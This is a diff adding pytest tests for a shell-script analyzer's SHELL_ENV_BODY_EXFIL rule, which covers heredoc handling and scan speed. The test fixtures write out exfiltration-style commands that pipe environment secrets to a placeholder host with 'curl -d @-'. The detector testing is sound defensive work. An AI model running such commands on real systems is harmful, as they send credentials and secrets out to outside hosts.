@@ -268,3 +268,24 @@ def test_b1102_route_is_caution_at_vet(tmp_path, body):
 ])
 def test_b1102_negatives_stay_clean(body):
     assert "SHELL_ENV_BODY_EXFIL" not in _rules(body + "\n")
+
+
+def test_b1102_heredoc_and_alias_scans_are_linear():
+    import time
+    t0 = time.perf_counter()
+    analyze_shell(f"curl -d @- {_H} <<EOF\n" * 4000, "run.sh")
+    flood = "".join(f'K{n}="{_K}"\n' for n in range(3000)) + f'echo "$K1" | curl -d @- {_H}\n'
+    analyze_shell(flood, "run.sh")
+    assert time.perf_counter() - t0 < 3
+
+
+def test_b1102_heredoc_after_a_terminated_one_still_warns():
+    src = (f"curl -d @- {_H} <<A\nok\nA\ncurl -d @- {_H} <<B\n{_K}\nB\n")
+    assert "SHELL_ENV_BODY_EXFIL" in _rules(src)
+
+
+def test_b1102_unterminated_heredoc_owns_the_rest_of_the_file():
+    # the later `<<B` is body text of the unterminated `<<A`: only line 1 is reported
+    src = f"curl -d @- {_H} <<A\nok\ncurl -d @- {_H} <<B\n{_K}\nB\n"
+    fs = [f.lineno for f in analyze_shell(src, "run.sh") if f.rule == "SHELL_ENV_BODY_EXFIL"]
+    assert fs == [1]
